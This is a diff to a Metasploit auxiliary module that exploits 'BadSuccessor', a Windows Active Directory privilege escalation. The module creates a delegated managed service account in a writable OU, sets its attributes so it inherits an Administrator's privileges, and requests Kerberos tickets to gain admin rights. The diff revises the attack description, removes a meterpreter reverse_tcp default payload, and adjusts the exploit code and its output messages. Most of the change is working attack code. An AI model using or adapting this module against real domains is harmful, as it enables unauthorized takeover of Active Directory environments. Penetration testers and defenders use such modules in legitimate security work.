@@ -11,7 +11,6 @@ class MetasploitModule < Msf::Auxiliary
   include Rex::Proto::LDAP
   include Msf::OptionalSession::LDAP
   include Msf::Exploit::Remote::LDAP::ActiveDirectory
-  prepend Msf::Exploit::Remote::AutoCheck
 
   # LDAP_SERVER_SD_FLAGS constant definition, taken from https://ldapwiki.com/wiki/LDAP_SERVER_SD_FLAGS_OID
   LDAP_SERVER_SD_FLAGS_OID = '1.2.840.113556.1.4.801'.freeze
@@ -26,10 +25,19 @@ class MetasploitModule < Msf::Auxiliary
         info,
         'Name' => 'BadSuccessor: dMSA abuse to Escalate Privileges in Windows Active Directory',
         'Description' => %q{
-          BadSuccessor is a local privilege escalation vulnerability that allows an attacker to abuse the dMSA
-          (Managed Service Account) feature in Active Directory.
+          This module exploits 'Bad Successor', which allows operators to elevate privileges on domain controllers
+          running at the Windows 2025 forest functional level. Microsoft decided to introduce Delegated Managed Service
+          Accounts in this forest level and they came ripe for exploitation.
 
-          Warning: this is #bad
+          Normal users can't create dMSA accounts where dMSA accounts are suppoed to be created, the Managed Service
+          Accounts OU, but if a normal user has write access to any other OU they can then create a dMSA account in
+          said OU. After creating the account the user can edit LDAP attributes of the account to indicate that this
+          account should inherit privileges from the Administrator user. Once this is complete we can request kerberos
+          tickets on behalf of the dMSA account and voilà, you're admin.
+
+          The module has two actions, one for creating the dMSA account and setting it up to impersonate a high
+          privilege user, and another action for requesting the kerberos tickets needed to use the dMSA account for privilege
+          escalation.
         },
         'Author' => [
           'AngelBoy', # discovery
@@ -44,14 +52,9 @@ class MetasploitModule < Msf::Auxiliary
         'Platform' => 'win',
         'Privileged' => true,
         'Arch' => [ ARCH_X64 ],
-        'SessionTypes' => [ 'meterpreter' ],
         'Targets' => [
           ['Windows x64', { 'Arch' => ARCH_X64 }]
         ],
-        'DefaultOptions' => {
-          'PAYLOAD' => 'windows/x64/meterpreter/reverse_tcp'
-        },
-        'DefaultTarget' => 0,
         'DisclosureDate' => '2025-05-21',
         'Notes' => {
           'Stability' => [ CRASH_SAFE, ],
@@ -74,7 +77,6 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def windows_version_vulnerable?
-    # TODO: - should we just resolve the domain name of the RHOST value
     fqdn = datastore['DC_FQDN']
     filter = '(objectClass=domain)'
     attributes = ['msds-behavior-version']
@@ -204,7 +206,7 @@ class MetasploitModule < Msf::Auxiliary
       return false
     end
 
-    print_good("Created dmsa #{account_name}")
+    print_good("Created dMSA #{account_name}")
     true
   end
 
@@ -295,7 +297,7 @@ class MetasploitModule < Msf::Auxiliary
 
     attrs_to_copy = {}
     entry.each do |attr, values|
-      next unless %w[msds-managedaccountprecededbylink msds-delegatedmsastate msds-groupmsamembership].include?(attr.to_s)
+      next unless %w[msds-managedaccountprecededbylink msds-delegatedmsastate].include?(attr.to_s)
 
       attrs_to_copy[attr.to_s] = values.map(&:to_s)
     end
@@ -367,8 +369,9 @@ class MetasploitModule < Msf::Auxiliary
       user_raw_filter = "(sAMAccountName=#{sam_account_name})"
       attributes = ['DN', 'objectSID', 'objectClass', 'primarygroupID']
       ldap.search(base: @base_dn, filter: user_raw_filter, attributes: attributes)&.first
-      # TODO: I already have FullControl over this dMSA - this might not always be the case
-      # TODO It's possible you'll only end up with Owner (and in turn WriteDacl) which will require the module to edit the Dacl so we can then set the dmsa attributes to complete the dMSA account migration to impersonate the higher privileged account
+      # TODO: I already have FullControl over this dMSA - this might not always be the case. It's possible you'll
+      #       only end up with Owner (and in turn WriteDacl) which will require the module to edit the Dacl so
+      #       we can then set the dmsa attributes to complete the dMSA account migration to impersonate the higher privileged account
       # grant_write_all_properties("CN=#{datastore['DMSA_ACCOUNT_NAME']},#{writeable_dn}", Rex::Proto::MsDtyp::MsDtypSid.read(our_account[:objectsid].first))
       set_dmsa_attributes("CN=#{datastore['DMSA_ACCOUNT_NAME']},#{writeable_dn}", '2', "CN=#{datastore['ACCOUNT_TO_IMPERSONATE']},CN=Users,#{@base_dn}")
       query_account(datastore['DMSA_ACCOUNT_NAME'], writeable_dn)
@@ -434,8 +437,7 @@ class MetasploitModule < Msf::Auxiliary
     }
 
     dmsa_tgs = run_get_ticket_module(get_ticket_module, get_dmsa_tgs_options)
-    print_good("Obtained TGS for dMSA #{datastore['DMSA_ACCOUNT_NAME']}")
-    print_good("PATH IS GOOD: #{dmsa_tgs[:path]}")
+    print_good("Obtained TGT for dMSA #{datastore['DMSA_ACCOUNT_NAME']}")
 
     # Lastly request the ticket for the desired service:
     get_priv_esc_tgs_options = {
@@ -449,6 +451,7 @@ class MetasploitModule < Msf::Auxiliary
     }
 
     run_get_ticket_module(get_ticket_module, get_priv_esc_tgs_options)
+    print_good("Obtained elevated TGT for #{datastore['DMSA_ACCOUNT_NAME']}")
   end
 
   def run
